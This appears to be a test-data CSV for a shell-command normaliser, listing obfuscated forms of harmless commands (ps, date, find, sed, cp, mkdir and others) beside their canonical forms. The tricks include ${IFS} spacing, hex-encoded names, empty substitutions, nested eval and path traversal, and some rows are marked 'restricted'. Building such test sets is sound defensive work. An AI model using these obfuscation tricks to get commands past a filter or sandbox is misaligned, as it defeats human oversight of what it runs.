+v01360,0,path,restricted,0,,,0,/bin/ps aux,/bin/ps aux
+v01361,0,path,restricted,0,,,0,//usr//bin/ps aux,/usr/bin/ps aux
+v01362,0,path,restricted,0,,,0,/usr/bin/ps aux,/usr/bin/ps aux
+v01363,0,wrapper,ok,1,1,1,0,sudo -n ps aux,sudo -n ps aux
+v01364,0,wrapper,ok,1,1,1,0,sudo ps aux,sudo ps aux
+v01365,0,chain,ok,1,1,1,0,true; ps aux,true; ps aux
+v01366,0,chain,ok,1,1,1,0,(ps aux),(ps aux)
+v01367,0,chain,ok,1,1,1,0,true && ps aux,true && ps aux
+v01368,0,var,ok,1,1,0,0,c=ps; $c aux,c=ps; $c aux
+v01369,0,var,ok,1,0,0,0,x=p; y=s; $x$y aux,x=p; y=s; $x$y aux
+v01370,0,brace,ok,1,1,0,0,"{ps,aux}","{ps,aux}"
+v01371,0,subst,ok,1,1,1,0,$(echo ps) aux,$(echo ps) aux
+v01372,0,subst,ok,1,1,0,0,$(printf '%s' ps) aux,$(printf %s ps) aux
+v01373,0,combo+quotes+ansi-c,ok,1,1,1,0,"p""""s aux",ps aux
+v01374,0,combo+chain+ifs+empty,ok,1,1,1,0,"true
+ps${IFS}$9aux",true;ps aux
+v01375,0,combo+empty+path,restricted,0,,,0,/bin/p$()s aux,/bin/ps aux
+v01376,0,combo+chain+path,ok,0,,,0,/bin/{ ps aux; },/bin/{ ps aux; }
+v01377,0,combo+quotes+chain+wrapper,ok,1,1,1,0,"eval 'eval '""'""'{ ""p""s aux; }'""'""''",{ ps aux; }
+v01378,0,combo+ansi-c+chain+quotes,ok,1,1,1,0,($'\160\163' aux),(ps aux)
+v01379,0,quotes,ok,1,1,1,0,"da""""te",date
+v01380,0,quotes,ok,1,1,1,0,"""dat""e",date
+v01381,0,quotes,ok,1,1,1,0,dat''e,date
+v01382,0,empty,ok,1,1,1,0,da$()te,date
+v01383,0,empty,ok,1,1,1,0,da$@te,date
+v01384,0,ansi-c,ok,1,1,1,0,$'\x64\x61\x74\x65',date
+v01385,0,path,restricted,0,,,0,/usr/bin/date,/usr/bin/date
+v01386,0,path,restricted,0,,,0,/usr/bin/../bin/date,/usr/bin/date
+v01387,0,path,restricted,0,,,0,/usr/./bin/date,/usr/bin/date
+v01388,0,wrapper,ok,1,1,1,0,eval date,date
+v01389,0,wrapper,ok,1,1,1,0,bash -c 'sh -c date',date
+v01390,0,wrapper,ok,1,1,1,0,sudo date,sudo date
+v01391,0,chain,ok,1,1,1,0,"true
+date",true;date
+v01392,0,chain,ok,1,1,1,0,true; date,true; date
+v01393,0,chain,ok,1,1,1,0,(date),(date)
+v01394,0,var,ok,1,1,1,0,c=date; $c,c=date; $c
+v01395,0,subst,ok,1,1,1,0,$(echo date),$(echo date)
+v01396,0,subst,ok,1,1,1,0,`echo date`,`echo date`
+v01397,0,combo+empty+quotes,ok,1,1,1,0,dat${9}e,date
+v01398,0,combo+ifs+chain+wrapper,ok,0,,,0,env FOO=1 (date),env FOO=1 (date)
+v01399,0,combo+empty+quotes+ansi-c,ok,1,1,1,0,dat$*e,date
+v01400,0,combo+chain+ansi-c+quotes,ok,1,1,1,0,$'\145\143\150\157' a; echo b; date,echo a; echo b; date
+v01401,0,combo+quotes+ifs+chain,ok,1,1,1,0,false || 'da'te,false || date
+v01402,0,combo+wrapper+ansi-c,ok,1,1,1,0,$'\142\141\163\150' -c 'sh -c date',date
+v01403,0,quotes,ok,1,1,1,0,"up""""time",uptime
+v01404,0,quotes,ok,1,1,1,0,up\time,uptime
+v01405,0,quotes,ok,1,1,1,0,upt\ime,uptime
+v01406,0,empty,ok,1,1,1,0,upt$()ime,uptime
+v01407,0,empty,ok,1,1,1,0,upt``ime,uptime
+v01408,0,empty,ok,1,1,1,0,up$@time,uptime
+v01409,0,ansi-c,ok,1,1,1,0,$'\x75\x70\x74\x69\x6d\x65',uptime
+v01410,0,ansi-c,ok,1,1,1,0,$'\165\160\164\151\155\145',uptime
+v01411,0,path,restricted,0,,,0,/usr/./bin/uptime,/usr/bin/uptime
+v01412,0,path,restricted,0,,,0,/bin/uptime,/bin/uptime
+v01413,0,wrapper,ok,1,1,1,0,nohup uptime,nohup uptime
+v01414,0,wrapper,ok,1,1,1,0,bash -c uptime,uptime
+v01415,0,wrapper,ok,1,1,1,0,eval uptime,uptime
+v01416,0,chain,ok,1,1,1,0,(uptime),(uptime)
+v01417,0,chain,ok,1,1,1,0,{ uptime; },{ uptime; }
+v01418,0,var,ok,1,0,0,0,x=u; y=ptime; $x$y,x=u; y=ptime; $x$y
+v01419,0,var,ok,1,1,1,0,c=uptime; $c,c=uptime; $c
+v01420,0,subst,ok,1,1,1,0,$(printf '%s' uptime),$(printf %s uptime)
+v01421,0,combo+empty+path+chain,restricted,0,,,0,{ /usr/./bin/upti${9}me; },{ /usr/bin/uptime; }
+v01422,0,combo+chain+path+empty,restricted,0,,,0,/us$()r/./bin/uptime & wait,/usr/bin/uptime & wait
+v01423,0,combo+path+ansi-c,restricted,0,,,0,/usr/bin/../bin/uptime,/usr/bin/uptime
+v01424,0,combo+wrapper+quotes+chain,ok,1,1,1,0,false || eva''l 'eval uptime',false || uptime
+v01425,0,combo+chain+path,restricted,0,,,0,/usr/bin/../bin/uptime ; true,/usr/bin/uptime ; true
+v01426,0,combo+ansi-c+path+quotes,restricted,0,,,0,/usr/bin/$'\x75\x70\x74\x69\x6d\x65',/usr/bin/uptime
+v01427,0,quotes,ok,1,1,1,0,"""fin""d . -name '*.c'",find . -name *.c
+v01428,0,quotes,ok,1,1,1,0,'f'ind . -name '*.c',find . -name *.c
+v01429,0,quotes,ok,1,1,1,0,'fin'd . -name '*.c',find . -name *.c
+v01430,0,ifs,ok,1,1,1,0,find${IFS}$9. -name '*.c',find . -name *.c
+v01431,0,ifs,ok,1,1,1,0,find$IFS$9.$IFS$9-name$IFS$9'*.c',find . -name *.c
+v01432,0,empty,ok,1,1,1,0,f$()ind . -name '*.c',find . -name *.c
+v01433,0,empty,ok,1,1,1,0,fi``nd . -name '*.c',find . -name *.c
+v01434,0,empty,ok,1,1,1,0,f${9}ind . -name '*.c',find . -name *.c
+v01435,0,ansi-c,ok,1,1,1,0,$'\x66\x69\x6e\x64' . -name '*.c',find . -name *.c
+v01436,0,ansi-c,ok,1,1,1,0,$'\146\151\156\144' . -name '*.c',find . -name *.c
+v01437,0,path,restricted,0,,,0,/usr/./bin/find . -name '*.c',/usr/bin/find . -name *.c
+v01438,0,path,restricted,0,,,0,/usr/bin/../bin/find . -name '*.c',/usr/bin/find . -name *.c
+v01439,0,path,restricted,0,,,0,//usr//bin/find . -name '*.c',/usr/bin/find . -name *.c
+v01440,0,wrapper,ok,1,1,1,0,"eval 'find . -name '""'""'*.c'""'""''",find . -name *.c
+v01441,0,wrapper,ok,1,1,1,0,env FOO=1 find . -name '*.c',env FOO=1 find . -name *.c
+v01442,0,wrapper,ok,1,1,1,0,nohup find . -name '*.c',nohup find . -name *.c
+v01443,0,chain,ok,1,1,1,0,echo a; echo b; find . -name '*.c',echo a; echo b; find . -name *.c
+v01444,0,chain,ok,1,1,1,0,find . -name '*.c' & wait,find . -name *.c & wait
+v01445,0,chain,ok,1,1,1,0,(find . -name '*.c'),(find . -name *.c)
+v01446,0,var,ok,1,0,0,0,x=fi; y=nd; $x$y . -name '*.c',x=fi; y=nd; $x$y . -name *.c
+v01447,0,var,ok,1,1,0,0,c=find; $c . -name '*.c',c=find; $c . -name *.c
+v01448,0,var,ok,1,0,0,0,x=fin; y=d; $x$y . -name '*.c',x=fin; y=d; $x$y . -name *.c
+v01449,0,brace,ok,1,1,0,0,"{find,.,-name,'*.c'}","{find,.,-name,*.c}"
+v01450,0,subst,ok,1,1,1,0,$(echo find) . -name '*.c',$(echo find) . -name *.c
+v01451,0,subst,ok,1,1,0,0,$(printf '%s' find) . -name '*.c',$(printf %s find) . -name *.c
+v01452,0,combo+empty+chain+ifs,ok,1,1,1,0,fi$()nd$IFS$9.$IFS$9-name$IFS$9'*.c'$IFS$9;$IFS$9true,find . -name *.c ; true
+v01453,0,combo+wrapper+ifs+ansi-c,ok,1,1,1,0,"bash${IFS}-c${IFS}'find${IFS}.${IFS}-name${IFS}'""'""'*.c'""'""''",find . -name *.c
+v01454,0,combo+quotes+path+empty,restricted,0,,,0,/bin/'f'ind . -name '*.c',/bin/find . -name *.c
+v01455,0,combo+ifs+quotes+empty,ok,1,1,1,0,find${IFS}.${IFS}-name${IFS}'*.c',find . -name *.c
+v01456,0,combo+wrapper+ifs+path,restricted,0,,,0,"/bin/../bin/sh${IFS}-c 'find . -name '""'""'*.c'""'""''",find . -name *.c
+v01457,0,combo+quotes+ifs+empty,ok,1,1,1,0,"""fin""d${IFS}.${IFS}-name${IFS}'*.c'",find . -name *.c
+v01458,0,quotes,ok,1,1,1,0,"se\d -n 1,5p file.txt","sed -n 1,5p file.txt"
+v01459,0,quotes,ok,1,1,1,0,"s''ed -n 1,5p file.txt","sed -n 1,5p file.txt"
+v01460,0,quotes,ok,1,1,1,0,"'s'ed -n 1,5p file.txt","sed -n 1,5p file.txt"
+v01461,0,ifs,ok,1,1,1,0,"sed${IFS}$9-n${IFS}$91,5p${IFS}$9file.txt","sed -n 1,5p file.txt"
+v01462,0,ifs,ok,1,1,1,0,"sed$IFS$9-n$IFS$91,5p$IFS$9file.txt","sed -n 1,5p file.txt"
+v01463,0,ifs,ok,1,1,1,0,"sed$IFS$9-n 1,5p file.txt","sed -n 1,5p file.txt"
+v01464,0,empty,ok,1,1,1,0,"se$()d -n 1,5p file.txt","sed -n 1,5p file.txt"
+v01465,0,empty,ok,1,1,1,0,"s$*ed -n 1,5p file.txt","sed -n 1,5p file.txt"
+v01466,0,ansi-c,ok,1,1,1,0,"$'\163\145\144' -n 1,5p file.txt","sed -n 1,5p file.txt"
+v01467,0,ansi-c,ok,1,1,1,0,"$'\x73\x65\x64' -n 1,5p file.txt","sed -n 1,5p file.txt"
+v01468,0,path,restricted,0,,,0,"/usr/./bin/sed -n 1,5p file.txt","/usr/bin/sed -n 1,5p file.txt"
+v01469,0,path,restricted,0,,,0,"/bin/../bin/sed -n 1,5p file.txt","/bin/sed -n 1,5p file.txt"
+v01470,0,path,restricted,0,,,0,"/bin/sed -n 1,5p file.txt","/bin/sed -n 1,5p file.txt"
+v01471,0,wrapper,ok,1,1,1,0,"nohup sed -n 1,5p file.txt","nohup sed -n 1,5p file.txt"
+v01472,0,wrapper,ok,1,1,1,0,"sudo bash -c 'sed -n 1,5p file.txt'","sudo sed -n 1,5p file.txt"
+v01473,0,wrapper,ok,1,1,1,0,"env FOO=1 sed -n 1,5p file.txt","env FOO=1 sed -n 1,5p file.txt"
+v01474,0,chain,ok,1,1,1,0,"false || sed -n 1,5p file.txt","false || sed -n 1,5p file.txt"
+v01475,0,chain,ok,1,1,1,0,"(sed -n 1,5p file.txt)","(sed -n 1,5p file.txt)"
+v01476,0,chain,ok,1,1,1,0,"echo a; echo b; sed -n 1,5p file.txt","echo a; echo b; sed -n 1,5p file.txt"
+v01477,0,var,ok,1,1,0,0,"c=sed; $c -n 1,5p file.txt","c=sed; $c -n 1,5p file.txt"
+v01478,0,var,ok,1,0,0,0,"x=s; y=ed; $x$y -n 1,5p file.txt","x=s; y=ed; $x$y -n 1,5p file.txt"
+v01479,0,brace,ok,1,1,0,0,"{sed,-n,1,5p,file.txt}","{sed,-n,1,5p,file.txt}"
+v01480,0,subst,ok,1,1,0,0,"$(printf '%s' sed) -n 1,5p file.txt","$(printf %s sed) -n 1,5p file.txt"
+v01481,0,subst,ok,1,1,1,0,"$(echo sed) -n 1,5p file.txt","$(echo sed) -n 1,5p file.txt"
+v01482,0,combo+chain+quotes+ifs,ok,1,1,1,0,"'tru'e
+sed$IFS$9-n 1,5p file.txt","true;sed -n 1,5p file.txt"
+v01483,0,combo+empty+quotes,ok,1,1,1,0,"se$*d -n 1,5p file.txt","sed -n 1,5p file.txt"
+v01484,0,combo+path+ifs+wrapper,restricted,0,,,0,"bash -c '/bin/sed$IFS$9-n 1,5p file.txt'","/bin/sed -n 1,5p file.txt"
+v01485,0,combo+quotes+wrapper+ansi-c,ok,1,1,1,0,"$'\x65\x6e\x76' se''d -n 1,5p file.txt","env sed -n 1,5p file.txt"
+v01486,0,combo+quotes+ifs,ok,1,1,1,0,"""se""d$IFS$9-n$IFS$91,5p$IFS$9file.txt","sed -n 1,5p file.txt"
+v01487,0,combo+ansi-c+wrapper,ok,1,1,1,0,"bash -c '$'""'""'\x73\x65\x64'""'""' -n 1,5p file.txt'","sed -n 1,5p file.txt"
+v01488,0,quotes,ok,1,1,1,0,"""c""p a.txt b.txt",cp a.txt b.txt
+v01489,0,quotes,ok,1,1,1,0,c''p a.txt b.txt,cp a.txt b.txt
+v01490,0,quotes,ok,1,1,1,0,'c'p a.txt b.txt,cp a.txt b.txt
+v01491,0,ifs,ok,1,1,1,0,cp${IFS}a.txt b.txt,cp a.txt b.txt
+v01492,0,ifs,ok,1,1,1,0,cp${IFS}a.txt${IFS}b.txt,cp a.txt b.txt
+v01493,0,ifs,ok,1,1,1,0,cp$IFS$9a.txt$IFS$9b.txt,cp a.txt b.txt
+v01494,0,empty,ok,1,1,1,0,c$*p a.txt b.txt,cp a.txt b.txt
+v01495,0,empty,ok,1,1,1,0,c$()p a.txt b.txt,cp a.txt b.txt
+v01496,0,ansi-c,ok,1,1,1,0,$'\x63\x70' a.txt b.txt,cp a.txt b.txt
+v01497,0,ansi-c,ok,1,1,1,0,$'\143\160' a.txt b.txt,cp a.txt b.txt
+v01498,0,path,restricted,0,,,0,/usr/bin/cp a.txt b.txt,/usr/bin/cp a.txt b.txt
+v01499,0,path,restricted,0,,,0,/bin/../bin/cp a.txt b.txt,/bin/cp a.txt b.txt
+v01500,0,wrapper,ok,1,1,1,0,env cp a.txt b.txt,env cp a.txt b.txt
+v01501,0,wrapper,ok,1,1,1,0,nohup cp a.txt b.txt,nohup cp a.txt b.txt
+v01502,0,wrapper,ok,1,1,1,0,"eval 'eval '""'""'cp a.txt b.txt'""'""''",cp a.txt b.txt
+v01503,0,chain,ok,1,1,1,0,{ cp a.txt b.txt; },{ cp a.txt b.txt; }
+v01504,0,chain,ok,1,1,1,0,echo a; echo b; cp a.txt b.txt,echo a; echo b; cp a.txt b.txt
+v01505,0,chain,ok,1,1,1,0,(cp a.txt b.txt),(cp a.txt b.txt)
+v01506,0,var,ok,1,1,0,0,c=cp; $c a.txt b.txt,c=cp; $c a.txt b.txt
+v01507,0,var,ok,1,0,0,0,x=c; y=p; $x$y a.txt b.txt,x=c; y=p; $x$y a.txt b.txt
+v01508,0,brace,ok,1,1,0,0,"{cp,a.txt,b.txt}","{cp,a.txt,b.txt}"
+v01509,0,subst,ok,1,1,1,0,$(echo cp) a.txt b.txt,$(echo cp) a.txt b.txt
+v01510,0,subst,ok,1,1,0,0,$(printf '%s' cp) a.txt b.txt,$(printf %s cp) a.txt b.txt
+v01511,0,combo+path+ifs,restricted,0,,,0,//usr//bin/cp${IFS}$9a.txt b.txt,/usr/bin/cp a.txt b.txt
+v01512,0,combo+ansi-c+quotes+wrapper,ok,1,1,1,0,timeout 5 $'\143\160' a.txt b.txt,timeout 5 cp a.txt b.txt
+v01513,0,combo+ansi-c+empty+wrapper,ok,1,1,1,0,nohup $'\x63\x70' a.txt b.txt,nohup cp a.txt b.txt
+v01514,0,combo+empty+chain,ok,1,1,1,0,"true
+c$()p a.txt b.txt",true;cp a.txt b.txt
+v01515,0,combo+chain+path,restricted,0,,,0,/usr/bin/cp a.txt b.txt & wait,/usr/bin/cp a.txt b.txt & wait
+v01516,0,combo+quotes+chain+empty,ok,1,1,1,0,('c'p a.txt b.txt),(cp a.txt b.txt)
+v01517,0,quotes,ok,1,1,1,0,m\v old.txt new.txt,mv old.txt new.txt
+v01518,0,quotes,ok,1,1,1,0,m''v old.txt new.txt,mv old.txt new.txt
+v01519,0,ifs,ok,1,1,1,0,mv$IFS$9old.txt$IFS$9new.txt,mv old.txt new.txt
+v01520,0,ifs,ok,1,1,1,0,mv${IFS}$9old.txt${IFS}$9new.txt,mv old.txt new.txt
+v01521,0,ifs,ok,1,1,1,0,mv${IFS}$9old.txt new.txt,mv old.txt new.txt
+v01522,0,empty,ok,1,1,1,0,m``v old.txt new.txt,mv old.txt new.txt
+v01523,0,empty,ok,1,1,1,0,m$*v old.txt new.txt,mv old.txt new.txt
+v01524,0,empty,ok,1,1,1,0,m$()v old.txt new.txt,mv old.txt new.txt
+v01525,0,ansi-c,ok,1,1,1,0,$'\x6d\x76' old.txt new.txt,mv old.txt new.txt
+v01526,0,ansi-c,ok,1,1,1,0,$'\155\166' old.txt new.txt,mv old.txt new.txt
+v01527,0,path,restricted,0,,,0,/usr/bin/mv old.txt new.txt,/usr/bin/mv old.txt new.txt
+v01528,0,path,restricted,0,,,0,/bin/../bin/mv old.txt new.txt,/bin/mv old.txt new.txt
+v01529,0,path,restricted,0,,,0,/usr/bin/../bin/mv old.txt new.txt,/usr/bin/mv old.txt new.txt
+v01530,0,wrapper,ok,1,1,1,0,nohup mv old.txt new.txt,nohup mv old.txt new.txt
+v01531,0,wrapper,ok,1,1,1,0,"eval 'eval '""'""'mv old.txt new.txt'""'""''",mv old.txt new.txt
+v01532,0,wrapper,ok,1,1,1,0,env FOO=1 mv old.txt new.txt,env FOO=1 mv old.txt new.txt
+v01533,0,chain,ok,1,1,1,0,echo ok | mv old.txt new.txt,echo ok | mv old.txt new.txt
+v01534,0,chain,ok,1,1,1,0,true && mv old.txt new.txt,true && mv old.txt new.txt
+v01535,0,var,ok,1,0,0,0,x=m; y=v; $x$y old.txt new.txt,x=m; y=v; $x$y old.txt new.txt
+v01536,0,var,ok,1,1,0,0,c=mv; $c old.txt new.txt,c=mv; $c old.txt new.txt
+v01537,0,brace,ok,1,1,0,0,"{mv,old.txt,new.txt}","{mv,old.txt,new.txt}"
+v01538,0,subst,ok,1,1,1,0,$(echo mv) old.txt new.txt,$(echo mv) old.txt new.txt
+v01539,0,subst,ok,1,1,0,0,$(printf '%s' mv) old.txt new.txt,$(printf %s mv) old.txt new.txt
+v01540,0,combo+ifs+path,restricted,0,,,0,/usr/bin/../bin/mv${IFS}old.txt${IFS}new.txt,/usr/bin/mv old.txt new.txt
+v01541,0,combo+chain+ifs+ansi-c,ok,1,1,1,0,mv$IFS$9old.txt$IFS$9new.txt$IFS$9;$IFS$9true,mv old.txt new.txt ; true
+v01542,0,combo+path+ifs,restricted,0,,,0,/bin/../bin/mv${IFS}old.txt${IFS}new.txt,/bin/mv old.txt new.txt
+v01543,0,combo+empty+path,restricted,0,,,0,/usr/bin/../bin/m$@v old.txt new.txt,/usr/bin/mv old.txt new.txt
+v01544,0,combo+chain+ifs+quotes,ok,1,1,1,0,{$IFS$9mv$IFS$9old.txt$IFS$9new.txt;$IFS$9},{ mv old.txt new.txt; }
+v01545,0,combo+quotes+wrapper,ok,1,1,1,0,"env FOO=1 ""m""v old.txt new.txt",env FOO=1 mv old.txt new.txt
+v01546,0,quotes,ok,1,1,1,0,"mkd""""ir build",mkdir build
+v01547,0,quotes,ok,1,1,1,0,"m""""kdir build",mkdir build
+v01548,0,quotes,ok,1,1,1,0,"""mk""dir build",mkdir build
+v01549,0,ifs,ok,1,1,1,0,mkdir${IFS}$9build,mkdir build
+v01550,0,empty,ok,1,1,1,0,m$()kdir build,mkdir build
+v01551,0,empty,ok,1,1,1,0,mk$*dir build,mkdir build
+v01552,0,ansi-c,ok,1,1,1,0,$'\x6d\x6b\x64\x69\x72' build,mkdir build
+v01553,0,ansi-c,ok,1,1,1,0,$'\155\153\144\151\162' build,mkdir build
+v01554,0,path,restricted,0,,,0,/bin/../bin/mkdir build,/bin/mkdir build
+v01555,0,path,restricted,0,,,0,/usr/bin/mkdir build,/usr/bin/mkdir build
+v01556,0,path,restricted,0,,,0,/usr/./bin/mkdir build,/usr/bin/mkdir build
+v01557,0,wrapper,ok,1,1,1,0,env mkdir build,env mkdir build
+v01558,0,wrapper,ok,1,1,1,0,sh -c 'mkdir build',mkdir build
+v01559,0,wrapper,ok,1,1,1,0,"eval 'eval '""'""'mkdir build'""'""''",mkdir build
+v01560,0,chain,ok,1,1,1,0,mkdir build & wait,mkdir build & wait
+v01561,0,chain,ok,1,1,1,0,true && mkdir build,true && mkdir build
+v01562,0,var,ok,1,0,0,0,x=mkd; y=ir; $x$y build,x=mkd; y=ir; $x$y build
+v01563,0,var,ok,1,0,0,0,x=mkdi; y=r; $x$y build,x=mkdi; y=r; $x$y build
+v01564,0,var,ok,1,1,0,0,c=mkdir; $c build,c=mkdir; $c build
+v01565,0,brace,ok,1,1,0,0,"{mkdir,build}","{mkdir,build}"
+v01566,0,subst,ok,1,1,1,0,`echo mkdir` build,`echo mkdir` build
+v01567,0,subst,ok,1,1,0,0,$(printf '%s' mkdir) build,$(printf %s mkdir) build
+v01568,0,combo+wrapper+ansi-c+empty,ok,1,1,1,0,$'\x73\x75\x64\x6f' mkdir build,sudo mkdir build
+v01569,0,combo+empty+wrapper+path,restricted,0,,,0,/usr/bin/../bin/bash -c 'mk$@dir build',mkdir build
+v01570,0,combo+ifs+wrapper+ansi-c,ok,1,1,1,0,$'\x65\x76\x61\x6c' 'mkdir$IFS$9build',mkdir build
+v01571,0,combo+path+empty+chain,restricted,0,,,0,(/us``r/bin/mkdir build),(/usr/bin/mkdir build)
+v01572,0,combo+quotes+wrapper+chain,ok,1,1,1,0,"(bash -c 'sh -c '""'""''""'""'""'""'""'""'""'""'mk'""'""'""'""'""'""'""'""'dir build'""'""'')",(mkdir build)
+v01573,0,combo+ansi-c+wrapper+quotes,ok,1,1,1,0,"sud''o bash -c '$'""'""'\x6d\x6b\x64\x69\x72'""'""' build'",sudo mkdir build
+v01574,0,quotes,ok,1,1,1,0,tou\ch file.txt,touch file.txt
+v01575,0,quotes,ok,1,1,1,0,'to'uch file.txt,touch file.txt
+v01576,0,quotes,ok,1,1,1,0,'t'ouch file.txt,touch file.txt
+v01577,0,ifs,ok,1,1,1,0,touch${IFS}$9file.txt,touch file.txt
+v01578,0,ifs,ok,1,1,1,0,touch$IFS$9file.txt,touch file.txt
+v01579,0,empty,ok,1,1,1,0,touc$*h file.txt,touch file.txt
+v01580,0,empty,ok,1,1,1,0,t``ouch file.txt,touch file.txt
+v01581,0,empty,ok,1,1,1,0,touc$()h file.txt,touch file.txt
+v01582,0,ansi-c,ok,1,1,1,0,$'\x74\x6f\x75\x63\x68' file.txt,touch file.txt
+v01583,0,ansi-c,ok,1,1,1,0,$'\164\157\165\143\150' file.txt,touch file.txt
+v01584,0,path,restricted,0,,,0,/bin/../bin/touch file.txt,/bin/touch file.txt
+v01585,0,path,restricted,0,,,0,/usr/./bin/touch file.txt,/usr/bin/touch file.txt
+v01586,0,wrapper,ok,1,1,1,0,env FOO=1 touch file.txt,env FOO=1 touch file.txt
+v01587,0,wrapper,ok,1,1,1,0,sudo touch file.txt,sudo touch file.txt
+v01588,0,chain,ok,1,1,1,0,echo a; echo b; touch file.txt,echo a; echo b; touch file.txt
+v01589,0,chain,ok,1,1,1,0,true; touch file.txt,true; touch file.txt
+v01590,0,var,ok,1,1,0,0,c=touch; $c file.txt,c=touch; $c file.txt
+v01591,0,var,ok,1,0,0,0,x=tou; y=ch; $x$y file.txt,x=tou; y=ch; $x$y file.txt
+v01592,0,brace,ok,1,1,0,0,"{touch,file.txt}","{touch,file.txt}"
+v01593,0,subst,ok,1,1,0,0,$(printf '%s' touch) file.txt,$(printf %s touch) file.txt
+v01594,0,subst,ok,1,1,1,0,$(echo touch) file.txt,$(echo touch) file.txt
+v01595,0,subst,ok,1,1,1,0,`echo touch` file.txt,`echo touch` file.txt
+v01596,0,combo+ansi-c+ifs,ok,1,1,1,0,$'\x74\x6f\x75\x63\x68'$IFS$9file.txt,touch file.txt
+v01597,0,combo+path+quotes,restricted,0,,,0,'/bin/to'uch file.txt,/bin/touch file.txt
+v01598,0,combo+ifs+quotes+path,restricted,0,,,0,//usr//bin/touch${IFS}$9file.txt,/usr/bin/touch file.txt
+v01599,0,combo+ifs+chain,ok,1,1,1,0,touch${IFS}file.txt & wait,touch file.txt & wait
+v01600,0,combo+ansi-c+path+wrapper,restricted,0,,,0,sudo /usr/bin/$'\164\157\165\143\150' file.txt,sudo /usr/bin/touch file.txt
+v01601,0,combo+quotes+path+chain,restricted,0,,,0,"true && /usr/bin/../bin/""t""ouch file.txt",true && /usr/bin/touch file.txt
+v01602,0,quotes,ok,1,1,1,0,"dif""""f a.txt b.txt",diff a.txt b.txt
+v01603,0,quotes,ok,1,1,1,0,"""di""ff a.txt b.txt",diff a.txt b.txt
+v01604,0,quotes,ok,1,1,1,0,'d'iff a.txt b.txt,diff a.txt b.txt
+v01605,0,ifs,ok,1,1,1,0,diff$IFS$9a.txt b.txt,diff a.txt b.txt
+v01606,0,ifs,ok,1,1,1,0,diff$IFS$9a.txt$IFS$9b.txt,diff a.txt b.txt
+v01607,0,empty,ok,1,1,1,0,di$()ff a.txt b.txt,diff a.txt b.txt
+v01608,0,empty,ok,1,1,1,0,dif${9}f a.txt b.txt,diff a.txt b.txt
+v01609,0,ansi-c,ok,1,1,1,0,$'\x64\x69\x66\x66' a.txt b.txt,diff a.txt b.txt
+v01610,0,ansi-c,ok,1,1,1,0,$'\144\151\146\146' a.txt b.txt,diff a.txt b.txt
+v01611,0,path,restricted,0,,,0,/bin/diff a.txt b.txt,/bin/diff a.txt b.txt
+v01612,0,path,restricted,0,,,0,//usr//bin/diff a.txt b.txt,/usr/bin/diff a.txt b.txt
+v01613,0,path,restricted,0,,,0,/usr/bin/../bin/diff a.txt b.txt,/usr/bin/diff a.txt b.txt
+v01614,0,wrapper,ok,1,1,1,0,bash -c 'diff a.txt b.txt',diff a.txt b.txt
+v01615,0,wrapper,ok,1,1,1,0,env diff a.txt b.txt,env diff a.txt b.txt
+v01616,0,wrapper,ok,1,1,1,0,sudo diff a.txt b.txt,sudo diff a.txt b.txt
+v01617,0,chain,ok,1,1,1,0,"true
+diff a.txt b.txt",true;diff a.txt b.txt
+v01618,0,chain,ok,1,1,1,0,diff a.txt b.txt & wait,diff a.txt b.txt & wait
+v01619,0,var,ok,1,0,0,0,x=dif; y=f; $x$y a.txt b.txt,x=dif; y=f; $x$y a.txt b.txt
+v01620,0,var,ok,1,1,0,0,c=diff; $c a.txt b.txt,c=diff; $c a.txt b.txt
+v01621,0,var,ok,1,0,0,0,x=di; y=ff; $x$y a.txt b.txt,x=di; y=ff; $x$y a.txt b.txt
+v01622,0,brace,ok,1,1,0,0,"{diff,a.txt,b.txt}","{diff,a.txt,b.txt}"
+v01623,0,subst,ok,1,1,0,0,$(printf '%s' diff) a.txt b.txt,$(printf %s diff) a.txt b.txt
+v01624,0,subst,ok,1,1,1,0,$(echo diff) a.txt b.txt,$(echo diff) a.txt b.txt
+v01625,0,subst,ok,1,1,1,0,`echo diff` a.txt b.txt,`echo diff` a.txt b.txt
+v01626,0,combo+wrapper+empty,ok,1,1,1,0,no$@hup diff a.txt b.txt,nohup diff a.txt b.txt
+v01627,0,combo+quotes+wrapper,ok,1,1,1,0,"sudo -n ""d""iff a.txt b.txt",sudo -n diff a.txt b.txt
+v01628,0,combo+wrapper+quotes+empty,ok,1,1,1,0,"eva\l 'eval '""'""'diff a.txt b.txt'""'""''",diff a.txt b.txt
+v01629,0,combo+wrapper+chain,ok,1,1,1,0,true; sudo diff a.txt b.txt,true; sudo diff a.txt b.txt
+v01630,0,combo+chain+ansi-c,ok,1,1,1,0,$'\x64\x69\x66\x66' a.txt b.txt & wait,diff a.txt b.txt & wait
+v01631,0,combo+quotes+ansi-c+chain,ok,1,1,1,0,('di'ff a.txt b.txt),(diff a.txt b.txt)
+v01632,0,quotes,ok,1,1,1,0,"""ba""sename /usr/lib/x",basename /usr/lib/x
+v01633,0,quotes,ok,1,1,1,0,'basen'ame /usr/lib/x,basename /usr/lib/x
+v01634,0,quotes,ok,1,1,1,0,basen\ame /usr/lib/x,basename /usr/lib/x
+v01635,0,ifs,ok,1,1,1,0,basename${IFS}/usr/lib/x,basename /usr/lib/x
+v01636,0,ifs,ok,1,1,1,0,basename${IFS}$9/usr/lib/x,basename /usr/lib/x
+v01637,0,empty,ok,1,1,1,0,ba${9}sename /usr/lib/x,basename /usr/lib/x
+v01638,0,empty,ok,1,1,1,0,b``asename /usr/lib/x,basename /usr/lib/x
+v01639,0,empty,ok,1,1,1,0,basenam$*e /usr/lib/x,basename /usr/lib/x
+v01640,0,ansi-c,ok,1,1,1,0,$'\142\141\163\145\156\141\155\145' /usr/lib/x,basename /usr/lib/x
+v01641,0,ansi-c,ok,1,1,1,0,$'\x62\x61\x73\x65\x6e\x61\x6d\x65' /usr/lib/x,basename /usr/lib/x
+v01642,0,path,restricted,0,,,0,/usr/bin/basename /usr/lib/x,/usr/bin/basename /usr/lib/x
+v01643,0,path,restricted,0,,,0,//usr//bin/basename /usr/lib/x,/usr/bin/basename /usr/lib/x
+v01644,0,wrapper,ok,1,1,1,0,"eval 'eval '""'""'basename /usr/lib/x'""'""''",basename /usr/lib/x
+v01645,0,wrapper,ok,1,1,1,0,timeout 5 basename /usr/lib/x,timeout 5 basename /usr/lib/x
+v01646,0,chain,ok,1,1,1,0,basename /usr/lib/x & wait,basename /usr/lib/x & wait
+v01647,0,chain,ok,1,1,1,0,(basename /usr/lib/x),(basename /usr/lib/x)
+v01648,0,chain,ok,1,1,1,0,false || basename /usr/lib/x,false || basename /usr/lib/x
+v01649,0,var,ok,1,1,0,0,c=basename; $c /usr/lib/x,c=basename; $c /usr/lib/x
